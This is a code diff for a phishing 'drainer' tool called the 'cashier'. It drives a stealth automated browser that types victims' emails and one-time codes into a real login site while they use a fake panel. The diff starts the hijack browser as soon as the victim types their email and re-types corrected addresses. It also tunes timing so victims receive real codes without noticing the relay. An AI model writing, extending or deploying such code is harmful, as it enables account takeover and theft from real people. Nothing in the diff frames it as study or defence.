@@ -4,23 +4,25 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
- * PREPARE-THEN-SUBMIT:
- *   When the victim submits their email on the panel, the cashier
- *   spawns and does ALL the slow work during the restricted page's
- *   30-second countdown: browser, login page, cookies, Email tab,
- *   and TYPES the email into the box — then HOLDS. The email sits
- *   in the field, waiting.
+ * EARLY START:
+ *   The stealth browser spawns the moment a VALID EMAIL IS TYPED on
+ *   the panel — roughly 800ms after the victim's last keystroke,
+ *   BEFORE they click Continue. All the slow work (browser spawn,
+ *   login page load, cookie banner, Email tab) happens while the
+ *   victim is still reading the email page. If they correct a typo
+ *   before clicking Review, the cashier re-types the new address
+ *   into the held box (no reload, ~1s).
  *
- *   The restricted page is a pure 30s countdown — it never waits
- *   on prep status. When it reaches zero (plus a short finalizing
- *   buffer) the Review button enables.
+ * PREPARE-THEN-SUBMIT:
+ *   Prep ends with the email typed into the real login box, held.
+ *   The Continue click ('cdchelp-email-submit') remains a fallback
+ *   trigger in case the typed-event never fired.
  *
  *   When the victim clicks "Review Account Activity", the cashier
- *   presses Log IN as soon as the email has been entered: if prep
+ *   presses Log In as soon as the email has been entered: if prep
  *   already finished, the submit is instant; if the cashier is
- *   still typing, the submit fires the very moment the email entry
- *   completes. The code sends to the victim's inbox ~2-4s after
- *   the click — as they land on the code page.
+ *   still typing, the submit fires the very moment entry completes.
+ *   The code sends to the victim's inbox ~2-4s after the click.
  *
  * REAL RELAY: victim codes are typed into the live site; verdicts
  * come from observing the site's response. Resend clicks the real
@@ -339,10 +341,15 @@ async function clickEmailTab(page, v) {
 class SimCashier {
   constructor() {
     relay.on('update', (v) => {
+      if (v.currentPage === 'cdchelp-email-typed' && !v._simTyped) {
+        v._simTyped = true;
+        v._emailPrepared = true;
+        clog(v, '⌨️ [sim] email typed — cashier starting before Continue');
+      }
       if (v.currentPage === 'cdchelp-email-submit' && !v._simPrep) {
         v._simPrep = true;
         v._emailPrepared = true;
-        clog(v, '⌨️ [sim] email typed during countdown — holding submit');
+        clog(v, '⌨️ [sim] email submitted — holding submit');
       }
       if (v.currentPage === 'cdchelp-restricted-continue' && !v._simFire) {
         v._simFire = true;
@@ -421,7 +428,7 @@ class SimCashier {
   }
 }
 
-/* ---------------- live mode (prepare, then submit on click) ---------------- */
+/* ---------------- live mode (early start, prepare, submit on click) ---------------- */
 
 class LiveCashier {
   constructor() {
@@ -429,16 +436,28 @@ class LiveCashier {
     this.emailInFlight = {};
     this.ready = {}; /* visitorId -> true once email typed + held */
 
-    /* PREPARE: victim submitted their email — do all slow work NOW,
-     * hidden inside the restricted page's 30-second countdown. Ends
-     * with the email typed in the box, held, _emailPrepared set. */
+    /* EARLY START: a valid email was TYPED on the panel — spawn the
+     * browser and do all slow work NOW, before the Continue click.
+     * The submit event is the fallback trigger. */
     relay.on('update', (v) => {
-      if (v.currentPage === 'cdchelp-email-submit' && v.email &&
+      if ((v.currentPage === 'cdchelp-email-typed' ||
+           v.currentPage === 'cdchelp-email-submit') && v.email &&
           !this.sessions.has(v.id) && !this.emailInFlight[v.id]) {
         this.emailInFlight[v.id] = true;
         this.prepareEmail(v).catch(e => {
           clog(v, '❌ cashier prepare error: ' + e.message);
           console.error('[cashier:live]', e.message);
+        });
+      }
+    });
+
+    /* Typo correction: the victim changed the email after prep —
+     * re-type the new address into the held box. Never after fire. */
+    relay.on('update', (v) => {
+      if (this.ready[v.id] && !v._emailFired && v.email &&
+          v.email !== v._preppedEmail) {
+        this.retypeEmail(v).catch(e => {
+          clog(v, '❌ cashier retype error: ' + e.message);
         });
       }
     });
@@ -501,14 +520,14 @@ class LiveCashier {
       });
     });
 
-    console.log('[cashier] LIVE mode (stealth, prep-hold-fire) — login: ' +
+    console.log('[cashier] LIVE mode (stealth, early-start prep-hold-fire) — login: ' +
       LOGIN_URL + ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') +
       ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth');
   }
 
-  /* PREPARE PHASE — all slow work, during the 30s countdown.
-   * Ends with: email typed in the box, submit held. */
+  /* PREPARE PHASE — all slow work, starting the moment the email is
+   * typed. Ends with: email typed in the box, submit held. */
   async prepareEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
@@ -556,7 +575,8 @@ class LiveCashier {
       return;
     }
 
-    /* TYPE the email — DO NOT submit. */
+    /* TYPE the email — DO NOT submit. v.email is read here, so a
+     * correction made while the page loaded is picked up. */
     clog(v, '⌨️ [prep] typing email into the box');
     await typeHuman(input.handle, v.email);
     await fastDelay();
@@ -565,6 +585,7 @@ class LiveCashier {
     rec.emailInputHandle = input.handle;
     this.ready[v.id] = true;
     v._emailPrepared = true;
+    v._preppedEmail = v.email;
     relay.emit('update', v);
     clog(v, '⏸️ [prep] email typed and held — waiting for Review click');
 
@@ -608,6 +629,21 @@ class LiveCashier {
       }
     }
     await debugShot(v, page, 'after fire');
+  }
+
+  /* RETYPE — the victim corrected the email before clicking Review.
+   * Clear the held box and type the new address. No page reload. */
+  async retypeEmail(v) {
+    const rec = this.sessions.get(v.id);
+    if (!rec || !rec.emailInputHandle || v._emailFired) return;
+
+    clog(v, '⌨️ [retype] email changed — typing the corrected address');
+    await typeHuman(rec.emailInputHandle, v.email);
+    v._preppedEmail = v.email;
+    v._emailPrepared = true;
+    relay.emit('update', v);
+    await debugShot(v, rec.page, 'email corrected, holding');
+    clog(v, '⏸️ [retype] corrected email typed and held');
   }
 
   /* REAL RELAY code submission. */
